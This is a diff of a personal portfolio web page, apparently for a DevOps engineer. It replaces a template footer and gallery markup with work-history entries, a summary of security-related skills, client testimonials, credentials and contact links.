-    ================================================== -->
-    <footer>
-      <div class="row">
-        <div class="col-full">
-          <div class="footer-logo">
-            <a class="footer-site-logo" href="#0"
-              ><img src="images/logo.png" alt="Homepage"
-            /></a>
+        <article class="rec" data-hash="10b9655f417817359f4b48ace3c42cac25db0029c7b634717b95d7039bdaabf1">
+          <p class="when" data-f>May to November 2022</p>
+          <div class="what">
+            <h3 data-f>Senior Engineer</h3>
+            <p class="org" data-f>xFlow Research</p>
+            <p data-f>Built Node.js APIs that run parallel jobs across multicore servers, secured with JWT, then stress-tested them with Artillery and tuned them against Prometheus and Grafana dashboards.</p>
           </div>
+          <p class="seal"><span class="seal-state">Sealed</span> <code>10b9655f41781735</code></p>
+        </article>
 
-          <ul class="footer-social">
-            <li>
-              <a href="https://github.com/Z-eeshan"
-                ><i class="akar-icons--github-fill" aria-hidden="true"></i
-                ><span>GitHub</span></a
-              >
-            </li>
-            <li>
-              <a href="https://www.linkedin.com/in/szeeshan-/"
-                ><i class="ri--linkedin-fill" aria-hidden="true"></i
-                ><span>LinkedIn</span></a
-              >
-            </li>
-            <li>
-              <a
-                href="https://scholar.google.com/citations?user=MPbeazQAAAAJ&hl=en&authuser=2"
-                ><i class="academicons--google-scholar" aria-hidden="true"></i
-                ><span>Google</span></a
-              >
-            </li>
-            <li>
-              <a href="https://www.upwork.com/freelancers/~01e38b7bfd16e4bb03"
-                ><i class="simple-icons--upwork" aria-hidden="true"></i
-                ><span>Upwork</span></a
-              >
-            </li>
-          </ul>
-        </div>
-      </div>
+        <article class="rec" data-hash="e2bda4eac4b59e792ef287ac6bd80a9500a68ad91926ef939c2952b5cdab9621">
+          <p class="when" data-f>February 2021 to April 2022</p>
+          <div class="what">
+            <h3 data-f>DevOps Engineer</h3>
+            <p class="org" data-f>Empire Holding B.V.</p>
+            <p data-f>Ran Rancher-based Kubernetes clusters and GitLab pipelines that built, scanned and deployed containers. Moved company infrastructure from AWS to on-premises servers with little downtime.</p>
+          </div>
+          <p class="seal"><span class="seal-state">Sealed</span> <code>e2bda4eac4b59e79</code></p>
+        </article>
 
-      <div class="row footer-bottom">
-        <div class="col-twelve">
-          <div class="copyright">
-            <span>© Copyright Zeeshan Saeed 2026</span>
-            <span
-              >Design by
-              <a href="https://www.styleshout.com/">styleshout</a></span
-            >
+        <article class="rec" data-hash="ccfb03e0983b6e678f8dbbba046688a017f0faf6bd535b8780b3d588cb8d5888">
+          <p class="when" data-f>May 2020 to November 2022</p>
+          <div class="what">
+            <h3 data-f>Freelance DevOps Engineer</h3>
+            <p class="org" data-f>Upwork</p>
+            <p data-f>Delivered PostgreSQL high-availability clusters, AWS to GCP migrations and disaster recovery, alongside the day jobs.</p>
           </div>
+          <p class="seal"><span class="seal-state">Sealed</span> <code>ccfb03e0983b6e67</code></p>
+        </article>
 
-          <div class="go-top">
-            <a class="smoothscroll" title="Back to Top" href="#top"
-              ><i class="im im-arrow-up" aria-hidden="true"></i
-            ></a>
+        <article class="rec" data-hash="04895f5bd1bd1195f02e2878d9c5566e03cdc33165e97cf0740aff8f61f984fb">
+          <p class="when" data-f>May to September 2020</p>
+          <div class="what">
+            <h3 data-f>System Administrator</h3>
+            <p class="org" data-f>zSoft</p>
+            <p data-f>Set up and hardened CentOS servers for PHP and Laravel apps, with SSL and automated MySQL backups.</p>
           </div>
-        </div>
-      </div>
-      <!-- end footer-bottom -->
-    </footer>
-    <!-- end footer -->
-
-    <!-- photoswipe background
-    ================================================== -->
-    <div aria-hidden="true" class="pswp" role="dialog" tabindex="-1">
-      <div class="pswp__bg"></div>
-      <div class="pswp__scroll-wrap">
-        <div class="pswp__container">
-          <div class="pswp__item"></div>
-          <div class="pswp__item"></div>
-          <div class="pswp__item"></div>
-        </div>
-
-        <div class="pswp__ui pswp__ui--hidden">
-          <div class="pswp__top-bar">
-            <div class="pswp__counter"></div>
-            <button
-              class="pswp__button pswp__button--close"
-              title="Close (Esc)"
-            ></button>
-            <button
-              class="pswp__button pswp__button--share"
-              title="Share"
-            ></button>
-            <button
-              class="pswp__button pswp__button--fs"
-              title="Toggle fullscreen"
-            ></button>
-            <button
-              class="pswp__button pswp__button--zoom"
-              title="Zoom in/out"
-            ></button>
-            <div class="pswp__preloader">
-              <div class="pswp__preloader__icn">
-                <div class="pswp__preloader__cut">
-                  <div class="pswp__preloader__donut"></div>
-                </div>
-              </div>
-            </div>
-          </div>
-          <div
-            class="pswp__share-modal pswp__share-modal--hidden pswp__single-tap"
-          >
-            <div class="pswp__share-tooltip"></div>
-          </div>
-          <button
-            class="pswp__button pswp__button--arrow--left"
-            title="Previous (arrow left)"
-          ></button>
-          <button
-            class="pswp__button pswp__button--arrow--right"
-            title="Next (arrow right)"
-          ></button>
-          <div class="pswp__caption">
-            <div class="pswp__caption__center"></div>
-          </div>
-        </div>
+          <p class="seal"><span class="seal-state">Sealed</span> <code>04895f5bd1bd1195</code></p>
+        </article>
       </div>
     </div>
-    <!-- end photoSwipe background -->
+  </section>
 
-    <div id="preloader">
-      <div id="loader"></div>
+  <section id="security" class="security" aria-labelledby="security-h">
+    <div class="wrap">
+      <h2 id="security-h">Security was already in the job</h2>
+      <dl>
+        <div><dt>Air-gapped delivery</dt><dd>Shipped ML stacks to customers whose networks never touch the internet: vendored dependencies, pre-pulled images, one command to install.</dd></div>
+        <div><dt>Tenant isolation</dt><dd>Codified VPC, EKS, PrivateLink and IAM boundaries in Terraform, so one customer’s workload stays away from another’s data.</dd></div>
+        <div><dt>Guardrails for AI agents</dt><dd>Put AWS guardrails around on-premises and cloud chat agents in regulated accounts.</dd></div>
+        <div><dt>Code and image scanning</dt><dd>Made scanning a pipeline step, with SonarQube at Afiniti and GitLab CI at Empire.</dd></div>
+        <div><dt>Certificate recovery</dt><dd>Brought a client’s critical Kubernetes cluster back after its internal certificates expired, with its data intact.</dd></div>
+        <div><dt>Research</dt><dd>Co-authored <cite>IoT based smart security system using PIR and microwave sensors</cite>, a 2019 conference paper. <a href="https://scholar.google.com/citations?user=MPbeazQAAAAJ&amp;hl=en">Google Scholar</a></dd></div>
+      </dl>
     </div>
+  </section>
 
-    <!-- Java Script
-    ================================================== -->
-    <script src="js/jquery-3.2.1.min.js"></script>
-    <script src="js/plugins.js"></script>
-    <script src="js/main.js"></script>
-  </body>
+  <section id="clients" class="clients wrap" aria-labelledby="clients-h">
+    <h2 id="clients-h">What freelance clients said</h2>
+    <figure class="lead-quote">
+      <blockquote>In my experience in the past decade I can count on one hand the number of technical experts I have genuinely enjoyed working with and Zeeshan is certainly on that hand.</blockquote>
+      <figcaption>Steven Valdez, DropAlley</figcaption>
+    </figure>
+    <div class="quotes">
+      <figure>
+        <blockquote>He is competent, intelligent, well skilled and (perhaps most importantly) trustworthy. His advice was always rational and well founded, and he proved himself able to deliver on spec and on time.</blockquote>
+        <figcaption>Fergus Partridge</figcaption>
+      </figure>
+      <figure>
+        <blockquote>Muhammad has been one of the best hires among dozens of Upwork projects.</blockquote>
+        <figcaption>Nick White</figcaption>
+      </figure>
+    </div>
+  </section>
+
+  <section class="about" aria-labelledby="about-h">
+    <img src="assets/pamukkale.webp" width="1152" height="864" loading="lazy" alt="Zeeshan sitting barefoot on white travertine terraces, facing a low sun over the valley.">
+    <div class="about-text">
+      <h2 id="about-h">Credentials, and the rest of it</h2>
+      <dl>
+        <div><dt>MS Computer Science</dt><dd>NUST, Islamabad, 2021 to 2025</dd></div>
+        <div><dt>BS Computer Science</dt><dd>IMSciences, Peshawar, 2016 to 2020, with a semester at Muğla Sıtkı Koçman University in Turkey</dd></div>
+        <div><dt>Certified Kubernetes Administrator</dt><dd>CNCF</dd></div>
+        <div><dt>Google IT Support Professional</dt><dd>Certificate</dd></div>
+        <div><dt>Tools I reach for</dt><dd>Kubernetes, AWS, Terraform, Ansible, Argo, Python, Go, Bash, Prometheus, Grafana, OpenTelemetry</dd></div>
+      </dl>
+      <p>Away from a screen I bake, take long walks and go looking for places like this one, the travertine terraces at Pamukkale.</p>
+    </div>
+  </section>
+  </div>
+</main>
+
+<footer id="contact" data-cam="5">
+  <div class="wrap foot">
+    <h2>Say hello</h2>
+    <a class="mail" href="mailto:contact@szeeshan.me">contact@szeeshan.me</a>
+    <ul>
+      <li><a href="https://www.linkedin.com/in/szeeshan-/">LinkedIn</a></li>
+      <li><a href="https://github.com/Z-eeshan">GitHub</a></li>
+      <li><a href="https://scholar.google.com/citations?user=MPbeazQAAAAJ&amp;hl=en">Google Scholar</a></li>
+      <li><a href="https://www.upwork.com/freelancers/~01e38b7bfd16e4bb03">Upwork</a></li>
+    </ul>
+    <p>Found a hole in this site? <a href="/.well-known/security.txt">security.txt</a> says where to report it. No cookies, no trackers, and nothing loaded from another server.</p>
+  </div>
+</footer>
+</body>
 </html>
